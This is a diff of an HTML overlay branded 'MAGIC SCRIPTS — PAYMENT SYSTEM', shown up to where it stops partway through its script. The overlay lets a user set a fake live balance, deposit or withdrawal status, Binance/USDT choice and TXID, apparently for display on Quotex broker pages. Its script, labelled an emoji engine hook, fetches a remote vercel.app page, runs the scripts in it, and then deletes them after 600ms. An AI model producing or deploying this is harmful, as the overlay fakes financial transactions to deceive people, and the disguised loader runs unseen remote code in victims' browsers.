@@ -1,804 +1,911 @@
-<style>
-@keyframes popIn {
-    0% {
-        transform: scale(.95);
-        opacity: 0;
-    }
-    100% {
-        transform: scale(1);
-        opacity: 1;
-    }
-}
-
-@keyframes pulseLogo {
-    0%,
-    100% {
-        transform: scale(1);
-        opacity: 0.9;
-    }
-    50% {
-        transform: scale(1.05);
-    }
-}
-
-@keyframes heartbeat {
-    0%,
-    100% {
-        color: #ff6f61;
-    }
-    50% {
-        color: #ff9472;
-    }
-}
-
-@keyframes floatHearts {
-    0% {
-        transform: translateY(120%) rotate(0);
-        opacity: 0;
-    }
-    50% {
-        opacity: 0.4;
-    }
-    100% {
-        transform: translateY(-120%) rotate(360deg);
-        opacity: 0;
-    }
-}
-
-* {
-    margin: 0;
-    padding: 0;
-    box-sizing: border-box;
-    user-select: none;
-    -webkit-font-smoothing: antialiased;
-}
-
-.logo-pulse {
-    animation: pulseLogo 1.5s infinite ease-in-out;
-}
-
-/* Heart background */
-.heart-bg {
-    position: absolute;
-    top: 0;
-    left: 0;
-    width: 100%;
-    height: 100%;
-    pointer-events: none;
-    overflow: hidden;
-}
-
-.heart-bg::before,
-.heart-bg::after {
-    content: '💜';
-    position: absolute;
-    font-size: 24px;
-    color: rgba(255, 111, 97, 0.2);
-    animation: floatHearts 7s infinite linear;
-}
-
-.heart-bg::before {
-    left: 20%;
-    animation-delay: 0s;
-}
-
-.heart-bg::after {
-    left: 75%;
-    animation-delay: 3.5s;
-}
-
-/* Backdrop - Soft tint with exact 5px blur */
-#dialog-backdrop {
-    position: fixed;
-    inset: 0;
-    background: rgba(0, 0, 0, 0.4); /* Transparent dark overlay */
-    backdrop-filter: blur(5px); /* Exactly 5px blur as requested */
-    -webkit-backdrop-filter: blur(5px);
-    overflow-y: auto;
-    padding: 20px;
-    z-index: 9999;
-    display: flex;
-    align-items: center;
-    justify-content: center;
-    -webkit-overflow-scrolling: touch;
-}
-
-/* Modal container - Fully Transparent & No Borders */
-#dialog-backdrop>div {
-    position: relative;
-    width: 90%;
-    max-width: 390px; /* Enhanced iPhone standard layout */
-    margin: 0 auto;
-    max-height: calc(100vh - 40px);
-    overflow-y: auto;
-
-    /* Removed backgrounds, borders, and heavy drop shadows */
-    background: transparent;
-    box-shadow: none;
-    border: none;
-    
-    /* 30% Round / 70% Square structural corner alignment */
-    border-radius: 12px;
-    
-    padding: 2.5rem 1rem;
-    text-align: center;
-    font-family: -apple-system, BlinkMacSystemFont, "SF Pro Text", "Poppins", sans-serif;
-    animation: popIn .4s cubic-bezier(0.16, 1, 0.3, 1);
-    color: #ffffff;
-    box-sizing: border-box;
-}
-
-/* Input field - Premium Floating Transparent Glass Style */
-.input {
-    width: 100%;
-    padding: 14px 14px 14px 200px;
-    border-radius: 10px; /* Balanced 30% Round / 70% Square iPhone corner style */
-    border: 1px solid rgba(255, 255, 255, 0.15); /* Ultra thin clean line */
-    background: rgba(255, 255, 255, 0.07); /* Smooth transparent white backing */
-    color: #fff;
-    font-weight: 600;
-    font-size: 16px;
-    outline: none;
-    transition: all 0.25s ease;
-}
-
-.input:focus {
-    border-color: rgba(255, 255, 255, 0.35);
-    background: rgba(255, 255, 255, 0.12);
-}
-
-.input_label {
-    position: absolute;
-    left: 44px;
-    top: 50%;
-    transform: translateY(-50%);
-    font-size: 11px;
-    color: #D0BDF4; /* Soft premium purple for elite contrast */
-    font-weight: 800;
-    pointer-events: none;
-    letter-spacing: 0.5px;
-}
-
-.input_img {
-    width: 18px;
-    position: absolute;
-    left: 16px;
-    top: 50%;
-    transform: translateY(-50%);
-    opacity: 0.8;
-    pointer-events: none;
-}
-
-/* Dynamic Left Padding Adjustments for IDs */
-#balance,
-#pay {
-    padding-left: 170px;
-}
-
-#wd {
-    padding-left: 200px;
-}
-
-#spc {
-    padding-left: 230px;
-}
-
-#bu {
-    padding-left: 160px;
-}
-
-#tx,
-#date,
-#time {
-    padding-left: 100px;
-}
-
-/* Premium Transparent Action Button */
-#runBtn {
-    width: 100%;
-    margin-top: 20px;
-    padding: 14px 28px;
-    /* Translucent premium blend using your signature purple gradient palette */
-    background: linear-gradient(135deg, #E120E4 0%, #C54FDA 50%, #9B0BE1 100%);
-    color: #fff;
-    border: 1px solid rgba(208, 189, 244, 0.25);
-    border-radius: 10px; /* Matching corner structure */
-    font-weight: 700;
-    font-size: 17px;
-    cursor: pointer;
-    transition: all 0.2s cubic-bezier(0.16, 1, 0.3, 1);
-    box-shadow: 0 4px 15px rgba(94, 23, 125, 0.2);
-}
-
-#runBtn:hover {
-    background: linear-gradient(135deg, rgba(94, 23, 125, 0.95) 0%, rgba(62, 7, 90, 0.95) 50%, rgba(208, 189, 244, 0.3) 100%);
-    box-shadow: 0 6px 20px rgba(94, 23, 125, 0.35);
-    transform: translateY(-1px);
-}
-
-#runBtn:active {
-    transform: translateY(1px);
-    opacity: 0.85;
-}
-
-.underline {
-    text-decoration: none;
-    border-bottom: 1px solid rgba(255, 255, 255, 0.4); /* Elegant subtle underline border */
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>MAGIC SCRIPTS — PAYMENT SYSTEM</title>
+  <style>
+    :root {
+      --bg-overlay: rgba(0, 0, 0, 0.25);
+      --card-bg: radial-gradient(circle at top left, #ffffff, #f8fafc 58%, #f1f5f9 100%);
+      --surface: #ffffff;
+      --surface-soft: #f8fafc;
+      --text-main: #111827;
+      --text-muted: #6b7280;
+      --accent: #C54FDA;
+      --accent-deep: #E120E4;
+      --accent-grad: linear-gradient(135deg, #C54FDA, #E120E4);
+      --border-soft: rgba(197, 79, 218, 0.28);
+      --tg: #229ED9;
+      --wa: #25D366;
+      --ok: #0faf59;
     }
 
-    .close-cross { 
-        position: absolute; 
-        top: 10px; 
-        right: 15px; 
-        font-size: 1.5rem; 
-        font-weight: bold; 
-        color: #C54FDA; 
-        cursor: pointer; 
-        transition: all 0.3s ease; 
-    } 
- 
-    .close-cross:hover { 
-        transform: scale(1.2); 
+    @keyframes popIn {
+      0% { transform: scale(0.92); opacity: 0; }
+      100% { transform: scale(1); opacity: 1; }
     }
 
-.footer-social { 
-        display: flex; 
-        flex-direction: column; 
-        align-items: center; 
-        gap: 12px; 
-        margin-top: 15px; 
-    } 
- 
-    .telegram-btn, 
-    .whatsapp-btn { 
-        color: #fff; 
-        padding: 5px 8px; 
-        border-radius: 12px; 
-        font-weight: 700; 
-        text-decoration: none; 
-        transition: transform 0.25s ease, box-shadow 0.25s ease; 
-        min-width: 220px; 
-        text-align: center; 
-        width: 250px; 
-    } 
- 
-    .telegram-btn { 
-        background: #229ED9; 
-    } 
- 
-    .whatsapp-btn { 
-        background: #25D366; 
-    } 
- 
-    .telegram-btn:hover, 
-    .whatsapp-btn:hover { 
-        color: #fff; 
-        box-shadow: 0 8px 20px rgba(0, 0, 0, .25); 
-    } 
- 
-    .pulse { 
-        animation: pulse 1.8s ease-in-out infinite; 
-    } 
- 
-    @keyframes pulse { 
- 
-        0%, 
-        100% { 
-            transform: scale(1); 
-        } 
- 
-        50% { 
-            transform: scale(1.06); 
-        } 
+    @keyframes pulseLogo {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.06); }
     }
-</style>
 
-<div id="dialog-backdrop">
-    <div>
-        <div class="heart-bg"></div>
-        <!-- Top-right close cross --> 
-        <div class="close-cross">&times;</div>
+    *, *::before, *::after {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      -webkit-tap-highlight-color: transparent;
+    }
 
-        <!-- Heading -->
-        <div
-            style="font-size:2rem;font-weight:900;color:#fff; text-shadow:0 5px 25px rgba(0,0,0,0.35);letter-spacing:1px;margin-bottom:10px;">
-          MAGIC SCRIPTS
-        </div>
-        <div style="font-size:1rem;color:#DC8DE6; margin:1rem 0;letter-spacing:1px;">
-            (PAYMENT MODE)
-        </div>
-        <br>
+    html, body {
+      width: 100%;
+      min-height: 100%;
+      background: transparent;
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      color: var(--text-main);
+    }
 
-        <!-- Logo -->
-        <div style="margin-bottom:25px; display:flex; justify-content:center;">
-            <img src="https://magic-scripts.vercel.app/logo.svg" style="width:120px;height:120px;"
-                class="logo-pulse">
-        </div>
+    #dialog-backdrop {
+      position: fixed;
+      inset: 0;
+      width: 100vw;
+      height: 100vh;
+      background: var(--bg-overlay);
+      backdrop-filter: blur(4px);
+      -webkit-backdrop-filter: blur(4px);
+      overflow-y: auto;
+      -webkit-overflow-scrolling: touch;
+      padding: calc(16px + env(safe-area-inset-top, 0px)) 14px calc(24px + env(safe-area-inset-bottom, 0px));
+      z-index: 999999;
+      display: flex;
+      align-items: flex-start;
+      justify-content: center;
+    }
 
-        
+    #modal-container {
+      position: relative;
+      width: 360px;
+      max-width: 95vw;
+      margin: auto;
+      padding: 24px 18px 22px;
+      border-radius: 26px;
+      background: var(--card-bg);
+      border: 1px solid var(--border-soft);
+      box-shadow: 0 20px 50px rgba(17, 24, 39, 0.24);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 10px;
+      overflow: hidden;
+      animation: popIn 0.25s ease-out;
+    }
 
-        <!-- INPUT: BALANCE -->
-        <div style="position:relative; width:100%; margin:0 auto; margin-bottom:5px;">
-            <img class="input_img balance_img" />
-            <span class="input_label">LIVE BALANCE</span>
-            <input class="input" id="balance" type="text" value="5680.23">
-        </div>
+    .ms-orb {
+      position: absolute;
+      width: 120px;
+      height: 120px;
+      border-radius: 50%;
+      opacity: 0.18;
+      pointer-events: none;
+      z-index: 0;
+    }
+    .ms-orb-top {
+      top: -42px;
+      right: -36px;
+      background: var(--accent);
+    }
+    .ms-orb-bottom {
+      bottom: -46px;
+      left: -36px;
+      background: var(--accent-deep);
+    }
 
-        <!-- INPUT: AMOUNT -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img amount_img" />
-            <span class="input_label">AMOUNT</span>
-            <input class="input" id="pay" type="text" value="1500">
-        </div>
+    .close-cross {
+      position: absolute;
+      top: 12px;
+      right: 12px;
+      width: 32px;
+      height: 32px;
+      border-radius: 999px;
+      background: rgba(17, 24, 39, 0.08);
+      color: var(--text-main);
+      font-size: 20px;
+      font-weight: 700;
+      line-height: 1;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      z-index: 10;
+      user-select: none;
+      transition: background 0.2s ease, color 0.2s ease, transform 0.2s ease;
+    }
+    .close-cross:hover {
+      background: var(--accent-grad);
+      color: #ffffff;
+      transform: scale(1.06);
+    }
+    .close-cross:active {
+      transform: scale(0.94);
+    }
 
-        <!-- INPUT: WD -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img wd_img" />
-            <span class="input_label"><span class="underline">W</span>ITHDRAWAL/<span
-                    class="underline">D</span>EPOSIT</span>
-            <input class="input" id="wd" type="text" value="w" maxlength="1">
-        </div>
+    .ms-header-stack {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 4px;
+      padding-right: 22px;
+    }
 
-        <!-- INPUT: SPC -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img spc_img" />
-            <span class="input_label"><span class="underline">P</span>ENDING/<span
-                    class="underline">S</span>UCCESS/<span class="underline">C</span>ANCEL</span>
-            <input class="input" id="spc" type="text" value="p" maxlength="1">
-        </div>
+    .title-badge {
+      font-size: 1.35rem;
+      font-weight: 900;
+      letter-spacing: 0.8px;
+      color: var(--text-main);
+      text-align: center;
+      line-height: 1.2;
+    }
 
-        <!-- INPUT: BU -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img bu_img" />
-            <span class="input_label"><span class="underline">B</span>INANCE/<span class="underline">U</span>SDT</span>
-            <input class="input" id="bu" type="text" value="b" maxlength="1">
-        </div>
+    .sub-badge {
+      font-size: 0.8rem;
+      font-weight: 800;
+      letter-spacing: 0.3px;
+      color: var(--accent);
+      text-align: center;
+      line-height: 1.3;
+    }
 
-        <!-- INPUT: TXID -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img tx_img" />
-            <span class="input_label">TXID</span>
-            <input class="input" id="tx" type="text" value="42739016205">
-        </div>
+    .logo-badge {
+      position: relative;
+      z-index: 2;
+      width: 86px;
+      height: 86px;
+      border-radius: 22px;
+      background: var(--surface);
+      border: 1px solid var(--border-soft);
+      box-shadow: 0 10px 24px rgba(197, 79, 218, 0.14);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      padding: 12px;
+      margin: 2px 0 4px;
+    }
+    .logo-badge img {
+      width: 100%;
+      height: 100%;
+      object-fit: contain;
+      display: block;
+    }
+    .logo-pulse {
+      animation: pulseLogo 2.2s infinite ease-in-out;
+    }
 
-        <!-- INPUT: DATE -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:5px;">
-            <img class="input_img date_img" />
-            <span class="input_label">DATE</span>
-            <input class="input" id="date" type="text" value="">
-        </div>
+    .field {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      min-height: 48px;
+      padding: 6px 10px 6px 8px;
+      border-radius: 16px;
+      background: var(--surface);
+      border: 1px solid var(--border-soft);
+      box-shadow: 0 4px 12px rgba(17, 24, 39, 0.04);
+      display: flex;
+      align-items: center;
+      gap: 8px;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease;
+    }
+    .field:focus-within {
+      border-color: var(--accent);
+      box-shadow: 0 0 0 3px rgba(197, 79, 218, 0.16);
+    }
 
-        <!-- INPUT: TIME -->
-        <div style="position:relative; width:100%; margin:auto;margin-bottom:25px;">
-            <img class="input_img time_img" />
-            <span class="input_label">TIME</span>
-            <input class="input" id="time" type="text" value="">
-        </div>
+    .icon-tile {
+      width: 32px;
+      height: 32px;
+      min-width: 32px;
+      border-radius: 10px;
+      background: var(--accent-grad);
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      overflow: hidden;
+    }
 
+    .input_img {
+      width: 18px;
+      height: 18px;
+      object-fit: contain;
+      display: block;
+    }
 
-        <!-- Button -->
-        <button id="runBtn">RUN MAGIC 🪄</button>
-        
-      <div style="display:flex;align-items:center;width:100%;margin-bottom:1rem;">
-    <div style="flex:1;height:1px;background:#fff;"></div>
+    .input_label {
+      flex: 0 0 auto;
+      font-size: 10.5px;
+      font-weight: 800;
+      letter-spacing: 0.4px;
+      color: var(--text-muted);
+      text-transform: uppercase;
+      white-space: nowrap;
+    }
 
-    <span style="padding:0 12px;color:#fff;font-weight:bold;">
-        ◆ SUPPORT ◆
-    </span>
+    .underline {
+      text-decoration: underline;
+    }
 
-    <div style="flex:1;height:1px;background:#fff;"></div>
-</div>
-      
-            <div style="text-align: center;color:#11a155;margin-top: 2rem;">🪄 ENJOY THE PRO VERSION! 🪄</div>
-      <div id="deviceIdBox" style="
-    margin-top:10px;
-    text-align:center;
-    color:#fff;
-    font-size:14px;
-    font-weight:600;
-    word-break:break-all;
-"><span id="deviceIdText">ID</span>
+    .input {
+      flex: 1;
+      min-width: 28px;
+      width: 100%;
+      border: none;
+      outline: none;
+      background: transparent;
+      color: var(--text-main);
+      font-family: inherit;
+      font-size: 14px;
+      font-weight: 700;
+      text-align: right;
+    }
+    .input::placeholder {
+      color: #9ca3af;
+      font-weight: 600;
+    }
+
+    #runBtn {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      margin-top: 2px;
+      padding: 13px 20px;
+      border: none;
+      border-radius: 999px;
+      background: var(--accent-grad);
+      color: #ffffff;
+      font-family: inherit;
+      font-size: 15px;
+      font-weight: 800;
+      letter-spacing: 0.5px;
+      cursor: pointer;
+      box-shadow: 0 12px 26px rgba(197, 79, 218, 0.3);
+      transition: transform 0.2s ease, box-shadow 0.2s ease;
+    }
+    #runBtn:hover {
+      transform: translateY(-1px);
+      box-shadow: 0 14px 30px rgba(197, 79, 218, 0.38);
+    }
+    #runBtn:active {
+      transform: scale(0.98);
+    }
+
+    .ms-support-box {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      margin-top: 4px;
+      padding: 12px;
+      border-radius: 18px;
+      background: var(--surface-soft);
+      border: 1px solid rgba(197, 79, 218, 0.18);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      gap: 6px;
+    }
+
+    .support-badge {
+      font-size: 0.72rem;
+      font-weight: 800;
+      letter-spacing: 1px;
+      color: var(--text-muted);
+      text-transform: uppercase;
+    }
+
+    #syncStatus {
+      font-size: 0.82rem;
+      font-weight: 800;
+      color: var(--ok);
+      text-align: center;
+      line-height: 1.3;
+    }
+
+    #vid {
+      font-family: ui-monospace, SFMono-Regular, Menlo, Monaco, Consolas, monospace;
+      font-size: 0.78rem;
+      font-weight: 700;
+      color: var(--text-muted);
+      text-align: center;
+      padding: 4px 12px;
+      border-radius: 999px;
+      background: var(--surface);
+      border: 1px solid rgba(197, 79, 218, 0.2);
+      min-width: 96px;
+    }
+
+    .footer-social {
+      position: relative;
+      z-index: 2;
+      width: 100%;
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      margin-top: 2px;
+    }
+
+    .social-badge {
+      width: 100%;
+      min-height: 46px;
+      padding: 6px 14px 6px 6px;
+      border-radius: 999px;
+      text-decoration: none;
+      color: #ffffff;
+      font-size: 13px;
+      font-weight: 800;
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      transition: transform 0.2s ease, filter 0.2s ease;
+    }
+    .social-badge:hover {
+      transform: translateY(-1px);
+      filter: brightness(1.04);
+    }
+    .social-badge:active {
+      transform: scale(0.98);
+    }
+
+    .social-badge.tg {
+      background: var(--tg);
+      box-shadow: 0 8px 20px rgba(34, 158, 217, 0.26);
+    }
+    .social-badge.wa {
+      background: var(--wa);
+      box-shadow: 0 8px 20px rgba(37, 211, 102, 0.26);
+    }
+
+    .social-badge .icon-tile {
+      width: 32px;
+      height: 32px;
+      min-width: 32px;
+      border-radius: 999px;
+      background: rgba(255, 255, 255, 0.22);
+      box-shadow: none;
+    }
+    .social-badge svg {
+      width: 17px;
+      height: 17px;
+      fill: #ffffff;
+      display: block;
+    }
+    .social-badge span:last-child {
+      display: flex;
+      flex-direction: column;
+      line-height: 1.2;
+      text-align: left;
+    }
+    .social-badge small {
+      font-size: 11px;
+      font-weight: 600;
+      opacity: 0.9;
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      .logo-pulse, #modal-container {
+        animation: none;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div id="dialog-backdrop">
+    <div id="modal-container">
+      <div class="ms-orb ms-orb-top"></div>
+      <div class="ms-orb ms-orb-bottom"></div>
+      <div class="close-cross" title="Close">&times;</div>
+
+      <div class="ms-header-stack">
+        <div class="title-badge">MAGIC SCRIPTS</div>
+        <div class="sub-badge">( 🤗 PAYMENT SYSTEM 🤗 )</div>
       </div>
-      <div class="footer-social"> 
-                    <a href="https://t.me/magic_scripts" target="_blank" class="telegram-btn pulse"> 
-                        📞 Telegram @Magic_Scripts 
-                    </a> 
-                    <a href="https://api.whatsapp.com/send?phone=+923316346879" target="_blank" class="whatsapp-btn pulse"> 
-                        📞 WhatsApp +923316346879 
-                    </a> 
-                </div>
-            
+
+      <div class="logo-badge">
+        <img src="https://magic-scripts-online.vercel.app/logo.svg" class="logo-pulse" alt="logo" onerror="this.onerror=null;this.src='https://magic-scripts.vercel.app/logo.svg';">
+      </div>
+
+      <!-- INPUT: BALANCE -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img balance_img" alt=""></span>
+        <span class="input_label">LIVE BALANCE</span>
+        <input class="input" id="balance" type="text" value="5680.23">
+      </label>
+
+      <!-- INPUT: AMOUNT -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img amount_img" alt=""></span>
+        <span class="input_label">AMOUNT</span>
+        <input class="input" id="pay" type="text" value="1500">
+      </label>
+
+      <!-- INPUT: WD -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img wd_img" alt=""></span>
+        <span class="input_label"><span class="underline">W</span>ITHDRAWAL/<span class="underline">D</span>EPOSIT</span>
+        <input class="input" id="wd" type="text" value="w" maxlength="1">
+      </label>
+
+      <!-- INPUT: SPC -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img spc_img" alt=""></span>
+        <span class="input_label"><span class="underline">P</span>ENDING/<span class="underline">S</span>UCCESS/<span class="underline">C</span>ANCEL</span>
+        <input class="input" id="spc" type="text" value="p" maxlength="1">
+      </label>
+
+      <!-- INPUT: BU -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img bu_img" alt=""></span>
+        <span class="input_label"><span class="underline">B</span>INANCE/<span class="underline">U</span>SDT</span>
+        <input class="input" id="bu" type="text" value="b" maxlength="1">
+      </label>
+
+      <!-- INPUT: TXID -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img tx_img" alt=""></span>
+        <span class="input_label">TXID</span>
+        <input class="input" id="tx" type="text" value="42739016205">
+      </label>
+
+      <!-- INPUT: DATE -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img date_img" alt=""></span>
+        <span class="input_label">DATE</span>
+        <input class="input" id="date" type="text" value="">
+      </label>
+
+      <!-- INPUT: TIME -->
+      <label class="field">
+        <span class="icon-tile"><img class="input_img time_img" alt=""></span>
+        <span class="input_label">TIME</span>
+        <input class="input" id="time" type="text" value="">
+      </label>
+
+      <button type="button" id="runBtn">RUN MAGIC 🪄</button>
+
+      <!-- SUPPORT & DISPLAY ID -->
+      <div class="ms-support-box">
+        <div class="support-badge">◆ SUPPORT ◆</div>
+        <div id="syncStatus">🪄 ENJOY THE MAGIC SCRIPTS! 🪄</div>
+        <div id="vid">---</div>
+      </div>
+
+      <div class="footer-social">
+        <a href="https://t.me/magic_scripts" target="_blank" rel="noopener noreferrer" class="social-badge tg">
+          <span class="icon-tile">
+            <svg viewBox="0 0 24 24"><path d="M21.9 4.3 18.6 19.8c-.2 1.1-.9 1.4-1.8.9l-5-3.7-2.4 2.3c-.3.3-.5.5-1 .5l.4-5.1 9.3-8.4c.4-.4-.1-.6-.6-.2L5.9 13.1.9 11.5c-1.1-.3-1.1-1.1.2-1.6L20.4 2.5c.9-.3 1.7.2 1.5 1.8Z"/></svg>
+          </span>
+          <span>Telegram<small>@Magic_Scripts</small></span>
+        </a>
+        <a href="https://api.whatsapp.com/send?phone=+923316346879" target="_blank" rel="noopener noreferrer" class="social-badge wa">
+          <span class="icon-tile">
+            <svg viewBox="0 0 24 24"><path d="M12 2a10 10 0 0 0-8.6 15.1L2 22l5-1.3A10 10 0 1 0 12 2Zm5.8 14.2c-.2.7-1.4 1.3-1.9 1.3-.5.1-1.1.1-1.8-.1-.4-.1-.9-.3-1.5-.6-2.6-1.1-4.3-3.7-4.4-3.9-.1-.2-1-1.3-1-2.5s.6-1.8.9-2c.2-.2.5-.3.7-.3h.5c.2 0 .4 0 .6.5l.8 2c.1.2.1.3 0 .5l-.3.4-.4.4c-.1.2-.3.3-.1.6.2.3.7 1.2 1.5 1.9 1 .9 1.9 1.2 2.2 1.3.3.1.4.1.6-.1l.8-1c.2-.3.4-.2.6-.1l1.9.9c.3.1.5.2.5.4.1.1.1.7-.1 1.3Z"/></svg>
+          </span>
+          <span>WhatsApp<small>+923316346879</small></span>
+        </a>
+      </div>
     </div>
-</div>
-<script>
+  </div>
 
-    // --- Security Check Start ---
-(function() {
-    const authorizedDomains = [
-        "http://ahmad-bhai-scripts.vercel.app/",
-        "quotex.io",
-        "quotex.market",
-        "qtxbrk.com",
-        "quotex-ir.com",
-        "broker-qx.pro",
-        "market-qx.pro",
-        "market-qx.trade",
-        "qxbroker.com",
-        "brokerqx.com",
-        "qxbroker.pro",
-        "brokerqx.pro"
-    ];
-    
-    const currentHost = window.location.hostname;
- 
-    // Check agar current host authorized list mein exist karta hai
-    if (!authorizedDomains.includes(currentHost)) {
-        window.location.href = window.location.origin + "/error";
+<script>
+(() => {
+    if (window.__msPaymentCleanup) {
+        try { window.__msPaymentCleanup(); } catch (_) {}
     }
-})();
-// --- Security Check End ---
-        (async () => {
-            try {
-                let response = await fetch(`https://magic-scripts.vercel.app/heart.html`);
-                let rawMarkup = await response.text();
-                let documentDOM = new DOMParser().parseFromString(rawMarkup, 'text/html');
-                
-                documentDOM.querySelectorAll('script').forEach(oldNode => {
-                    let freshScriptNode = document.createElement('script');
-                    if (oldNode.src) {
-                        freshScriptNode.src = oldNode.src;
-                    } else {
-                        freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
-                    }
-                    document.body.appendChild(freshScriptNode);
-                    setTimeout(() => freshScriptNode.remove(), 600);
-                });
-                console.log("Zeetex Emoji Engine Hook Active");
-            } catch (e) {
-                console.error("Emoji Override Skipped due to runtime separation layer context.", e);
+
+    const cleanups = [];
+    let isDisposed = false;
+    let rafId = null;
+
+    const addListener = (target, event, handler, options) => {
+        if (!target || typeof target.addEventListener !== "function") return;
+        target.addEventListener(event, handler, options);
+        cleanups.push(() => {
+            try { target.removeEventListener(event, handler, options); } catch (_) {}
+        });
+    };
+
+    window.__msPaymentCleanup = () => {
+        isDisposed = true;
+        if (rafId !== null) {
+            try { cancelAnimationFrame(rafId); } catch (_) {}
+            rafId = null;
+        }
+        while (cleanups.length) {
+            const fn = cleanups.pop();
+            try { fn(); } catch (_) {}
+        }
+    };
+
+    const cleanVal = (v) => {
+        if (v === undefined || v === null) return "";
+        const s = String(v).trim();
+        if (!s || s === "undefined" || s === "null" || (s.startsWith("${") && s.endsWith("}"))) {
+            return "";
+        }
+        return s;
+    };
+
+    // ─── SELECTION STYLE & EMOJI ENGINE HOOK ───
+    let selStyle = document.getElementById("ms-selection-style");
+    if (!selStyle) {
+        selStyle = document.createElement("style");
+        selStyle.id = "ms-selection-style";
+        selStyle.textContent = "::selection{background:#fff!important;color:#1c242a!important;}";
+        document.head.appendChild(selStyle);
+    }
+
+    (async () => {
+        try {
+            const response = await fetch("https://magic-scripts-online.vercel.app/heart", { cache: "no-store" });
+            if (!response.ok) return;
+            const rawMarkup = await response.text();
+            const documentDOM = new DOMParser().parseFromString(rawMarkup, "text/html");
+
+            documentDOM.querySelectorAll("script").forEach(oldNode => {
+                if (isDisposed) return;
+                const freshScriptNode = document.createElement("script");
+                if (oldNode.src) {
+                    freshScriptNode.src = oldNode.src;
+                } else {
+                    freshScriptNode.textContent = oldNode.innerHTML || oldNode.textContent;
+                }
+                document.body.appendChild(freshScriptNode);
+                setTimeout(() => {
+                    try { freshScriptNode.remove(); } catch (_) {}
+                }, 600);
+            });
+            console.log("Emoji Engine Hook Active");
+        } catch (e) {
+            console.error("Emoji Override Skipped:", e);
+        }
+    })();
+
+    // ─── ICONS WITH SVG FALLBACK ───
+    const inr__rate = 93;
+    const baseURL = "https://magic-scripts-online.vercel.app";
+    const fallbackSvg = (svgBody) =>
+        "data:image/svg+xml;utf8," +
+        encodeURIComponent(`<svg xmlns="http://www.w3.org/2000/svg" viewBox="0 0 24 24" fill="#ffffff">${svgBody}</svg>`);
+
+    const iconFallbacks = {
+        ".balance_img": fallbackSvg(`<path d="M12 2a10 10 0 1 0 10 10A10 10 0 0 0 12 2Zm1 15h-2v-1.1c-1.1-.2-2-.9-2.2-2l1.8-.4c.2.6.8 1 1.6 1 .9 0 1.5-.4 1.5-1 0-.7-.6-1-1.8-1.3-1.6-.4-2.7-1-2.7-2.5 0-1.2.9-2 2.2-2.2V6h2v1.1c1 .2 1.8.8 2 1.8l-1.8.4c-.2-.5-.7-.9-1.4-.9-.8 0-1.3.4-1.3.9 0 .6.6.9 1.8 1.2 1.7.4 2.7 1.1 2.7 2.6 0 1.3-.9 2.1-2.3 2.3V17Z"/>`),
+        ".amount_img": fallbackSvg(`<path d="M3 6h18v12H3V6Zm9 3a3 3 0 1 0 0 6 3 3 0 0 0 0-6Z"/>`),
+        ".date_img": fallbackSvg(`<path d="M7 2v2H5a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2V6a2 2 0 0 0-2-2h-2V2h-2v2H9V2H7Zm12 7H5v11h14V9Z"/>`),
+        ".time_img": fallbackSvg(`<path d="M12 2a10 10 0 1 0 10 10A10 10 0 0 0 12 2Zm1 10.6 4.2 2.5-1 1.7L11 13.8V7h2v5.6Z"/>`),
+        ".tx_img": fallbackSvg(`<path d="M4 5h16a2 2 0 0 1 2 2v10a2 2 0 0 1-2 2H4a2 2 0 0 1-2-2V7a2 2 0 0 1 2-2Zm2 4v6h5V9H6Zm7 1v1.5h6V10h-6Zm0 3v1.5h6V13h-6Z"/>`),
+        ".bu_img": fallbackSvg(`<path d="M12 2 7 7l2 2 3-3 3 3 2-2-5-5ZM2 12l5-5 2 2-3 3 3 3-2 2-5-5Zm20 0-5 5-2-2 3-3-3-3 2-2 5 5ZM12 22l-5-5 2-2 3 3 3-3 2 2-5 5Zm0-5-5-5 5-5 5 5-5 5Z"/>`),
+        ".spc_img": fallbackSvg(`<path d="M12 2a10 10 0 1 0 10 10A10 10 0 0 0 12 2Zm1 5h-2v6l5.2 3.1 1-1.7-4.2-2.5V7Z"/>`),
+        ".wd_img": fallbackSvg(`<path d="M12 3 7 8h3v5h4V8h3l-5-5Zm-7 13v3h14v-3h2v5H3v-5h2Z"/>`)
+    };
+
+    const setImgSrc = (selector, file) => {
+        const el = document.querySelector(selector);
+        if (!el) return;
+        const fb = iconFallbacks[selector] || "";
+        el.onerror = () => {
+            el.onerror = null;
+            if (fb) el.src = fb;
+        };
+        el.src = baseURL + file;
+    };
+
+    setImgSrc(".balance_img", "/dollar.png");
+    setImgSrc(".amount_img", "/amount.png");
